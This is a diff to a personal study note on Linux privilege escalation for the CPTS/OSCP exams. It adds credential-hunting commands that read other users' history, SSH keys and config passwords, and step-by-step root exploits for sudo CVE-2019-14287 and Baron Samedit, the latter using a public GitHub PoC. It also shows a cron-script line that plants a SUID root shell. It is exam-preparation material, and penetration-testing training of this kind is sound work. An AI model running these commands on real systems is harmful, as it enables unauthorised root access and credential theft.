@@ -2,6 +2,11 @@
 
 Privilege escalation ("privesc") means going from the low-privilege user your first shell runs as (e.g. `www-data`) to **root**, the all-powerful account (UID 0). The method never changes: **enumerate first, exploit second**. Run the Quick First Pass, note every hit, then open the matching §3 section.
 
+> **Contents**  
+> **Start:** [[#1. Quick First Pass — run this block on every box|§1 Quick First Pass]] · [[#Offline triage script — SUID + sudo + capabilities in one paste|Offline triage]] · [[#2. Automated Tools|§2 Tools]]  
+> **Vectors:** [[#3.1 Dangerous Groups|3.1 Groups]] · [[#3.2 Sudo|3.2 Sudo]] · [[#3.3 SUID Binaries|3.3 SUID]] · [[#3.4 Capabilities|3.4 Capabilities]] · [[#3.5 Scheduled Jobs — cron, systemd timers, pspy|3.5 Cron/timers]] · [[#3.6 Writable passwd or readable shadow|3.6 passwd/shadow]] · [[#3.7 Credentials & SSH Keys|3.7 Creds & keys]] · [[#3.8 NFS no_root_squash|3.8 NFS]] · [[#3.9 Kernel / Public Exploits — LAST RESORT|3.9 Kernel/CVE]]  
+> **Other:** [[#4. Situational Awareness — know the box|§4 Situational awareness]] · [[#5. Reference|§5 Reference]] · [[#6. Exam Tips (CPTS / OSCP)|§6 Exam Tips]]
+
 > **How to use this note**
 > 
 > - **§1 Quick First Pass** — one block to run on every box. Each line is tagged with the §3 section that explains and exploits it. Plus an **offline triage script** that pre-sorts SUID / sudo / capability results.
@@ -27,18 +32,55 @@ Privilege escalation ("privesc") means going from the low-privilege user your fi
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-id                                          # §3.1 groups: docker/lxd/disk/adm = often instant root
-sudo -l                                     # §3.2 what may I run with sudo, and AS WHOM?
-sudo -V | head -1                           # §3.2 sudo version → vulnerable sudo (Case 4)
-find / -type f -perm -4000 -ls 2>/dev/null  # §3.3 SUID binaries
-getcap -r / 2>/dev/null                     # §3.4 capabilities
-cat /etc/crontab; ls -la /etc/cron.d/       # §3.5 scheduled jobs (cron)
-systemctl list-timers --all                 # §3.5 scheduled jobs (systemd timers)
-ls -la /etc/passwd /etc/shadow              # §3.6 writable passwd / readable shadow
-cat ~/.bash_history 2>/dev/null             # §3.7 passwords typed into commands
-ls -la /opt /home /var/www 2>/dev/null      # §3.7 configs / non-standard scripts
-cat /etc/exports 2>/dev/null                # §3.8 NFS shares (no_root_squash?)
-uname -a                                    # §3.9 kernel version — LAST resort
+# §3.1 groups: docker/lxd/disk/adm = often instant root
+id
+# §3.1 writable docker socket = root, even without docker group
+ls -la /var/run/docker.sock 2>/dev/null
+
+# §3.2 what may I run with sudo, and AS WHOM?
+sudo -l
+# §3.2 sudo version → vulnerable sudo (Case 4)
+sudo -V | head -1
+
+# §3.3 SUID binaries (pkexec listed? → check PwnKit, CVE-2021-4034)
+find / -type f -perm -4000 -ls 2>/dev/null
+
+# §3.4 capabilities
+getcap -r / 2>/dev/null
+
+# §3.5 scheduled jobs (cron)
+cat /etc/crontab; ls -la /etc/cron.d/
+# §3.5 scheduled jobs (systemd timers)
+systemctl list-timers --all
+# §3.5 custom scripts/apps running as root (cron jobs show here too)
+ps aux | grep -i root
+
+# §3.6 writable passwd / readable shadow
+ls -la /etc/passwd /etc/shadow
+
+# §3.7 passwords typed into commands
+cat ~/.bash_history 2>/dev/null
+# §3.7 OTHER users' history, if readable
+cat /home/*/.bash_history 2>/dev/null
+# §3.7 readable private keys (id_rsa) → ssh as that user
+ls -la /home/*/.ssh /root/.ssh 2>/dev/null
+# §3.7 credentials in environment variables
+env | grep -iE "pass|key|secret|token"
+# §3.7 passwords in configs (DB creds → reuse with su)
+grep -rniE "pass(word)?\s*[=:]" /var/www /opt /etc 2>/dev/null | head -50
+# §3.7 configs / non-standard scripts
+ls -la /opt /home /var/www 2>/dev/null
+# §3.7 local mail: lab boxes leave hints and passwords here
+ls /var/mail /var/spool/mail 2>/dev/null
+
+# §3.8 NFS shares (no_root_squash?)
+cat /etc/exports 2>/dev/null
+
+# §4 services on 127.0.0.1 only (DB, web admin) → tunnel to them
+ss -tlnp
+
+# §3.9 kernel version — LAST resort
+uname -a
 ```
 
 Then start **linpeas** (§2) and work your hits **in §3 order** while it runs — don't wait for it. Groups and sudo are checked first because they're the fastest wins.
@@ -273,16 +315,54 @@ Check `sudo -V`. These are sudo-proper CVEs and belong here, not under kernel ex
 |**CVE-2019-14287**|< 1.8.28|sudoers excludes root, e.g. `(ALL, !root)`|`sudo -u#-1 <cmd>` runs as uid 0|
 |**CVE-2023-22809**|1.8.0–1.9.12p1|you have `sudoedit` rights|`EDITOR='vi -- /etc/sudoers'` edits arbitrary root files|
 
+**CVE-2019-14287: "everyone except root" rule**
+
+You need: `sudo -l` shows a line with `!root`, e.g. `(ALL, !root) /bin/bash`, and sudo < 1.8.28. The rule means "you may run bash as any user _except_ root". Asking for user ID `-1` slips past the check, and sudo turns `-1` into `0`, which is root.
+
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-# CVE-2019-14287 — the "!root" exclusion that isn't:
-#   sudoers: svc ALL=(ALL, !root) /bin/bash
-sudo -u#-1 /bin/bash            # -1 → uid 0 → root
-
-# CVE-2021-3156 — when sudo -l gives you nothing: grab a public PoC, check arch/libc, READ then run.
+# 1. Confirm the rule (look for !root in the run-as part)
+sudo -l
+# 2. Run the allowed command as uid -1 (= root)
+sudo -u#-1 /bin/bash
+# 3. Check
+id
 ```
 
-> **Baron Samedit is the move when `sudo -l` is empty or password-gated** — it ignores the sudoers policy entirely. Confirm the version first; patched builds (1.8.31p2+, 1.9.5p1+) are not vulnerable.
+**CVE-2021-3156: "Baron Samedit"**
+
+You need: only a shell as any user. No sudo rights and no password needed, so this is the one to try when `sudo -l` gives nothing or asks for a password you don't have.
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# 1. Check the version (1.8.2–1.8.31p2 or 1.9.0–1.9.5p1 = maybe vulnerable)
+sudo -V | head -1
+# 2. Real test (distros backport fixes, so the version alone can lie)
+#    "sudoedit: /: not a regular file" → VULNERABLE
+#    "usage: sudoedit ..."             → patched
+sudoedit -s /
+# 3. Note the OS version, the exploit has per-distro targets
+cat /etc/os-release
+```
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+# 4. Get the PoC and send it to the target (see [[file_transfers]])
+git clone https://github.com/blasty/CVE-2021-3156
+```
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# 5. Compile on the target (needs gcc/make there)
+cd CVE-2021-3156 && make
+# 6. List targets, pick the one matching your OS + sudo version
+./sudo-hax-me-a-sandwich
+./sudo-hax-me-a-sandwich <target_id>
+# 7. Check
+id
+```
+
+> **Correction (old note said these were patched):** 1.8.31p2 and 1.9.5p1 are the last _vulnerable_ versions. The fix is in **1.9.5p2**. Trust `sudoedit -s /` over the version number. No gcc on the target? Compile on a machine with the same OS/glibc, or try worawit's Python version (`exploit_nss.py`, github.com/worawit/CVE-2021-3156). Read any PoC before running it. **Have a Meterpreter session?** `exploit/linux/local/sudo_baron_samedit` does it for you (CPTS, or your one OSCP Metasploit machine) → [[metasploit_post]].
 
 #### Quick decision flow
 
@@ -585,7 +665,7 @@ echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> script.sh   # �
 
 ---
 
-### 3.6 Writable `/etc/passwd` / readable `/etc/shadow`
+### 3.6 Writable passwd or readable shadow
 
 **Check:** `ls -la /etc/passwd /etc/shadow` · **Vulnerable if:** `/etc/passwd` is writable by you, `/etc/shadow` is readable, or a sudo/SUID file tool (§3.2 / §3.3) can write or read them.
 
@@ -628,7 +708,7 @@ sudo -l                                      # …and as a sudo password
 
 ---
 
-### 3.8 NFS (`no_root_squash`)
+### 3.8 NFS no_root_squash
 
 **Check:** `cat /etc/exports` (on the target) or `showmount -e <target>` (from your box) · **Vulnerable if:** an export has `no_root_squash` and you can mount it from your machine as root. More NFS enumeration → [[enumeration]] (NFS section).
 
